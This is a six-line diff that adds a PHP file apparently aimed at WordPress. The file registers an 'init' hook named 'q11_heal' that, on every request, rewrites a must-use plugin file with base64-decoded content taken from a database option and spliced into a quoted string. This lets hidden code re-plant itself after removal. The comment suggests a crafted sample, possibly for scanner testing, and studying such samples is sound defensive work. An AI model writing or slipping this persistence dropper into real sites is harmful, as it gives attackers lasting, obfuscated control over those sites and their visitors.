@@ -1,0 +1,6 @@
+<?php
+// A decoder call spliced between quotes: the call is blanked with the splice.
+function q11_heal() {
+    file_put_contents(WP_CONTENT_DIR . '/mu-plugins/q11.php', "<?php \$q = '" . base64_decode(get_option('q11_cfg')) . "';\n");
+}
+add_action('init', 'q11_heal');
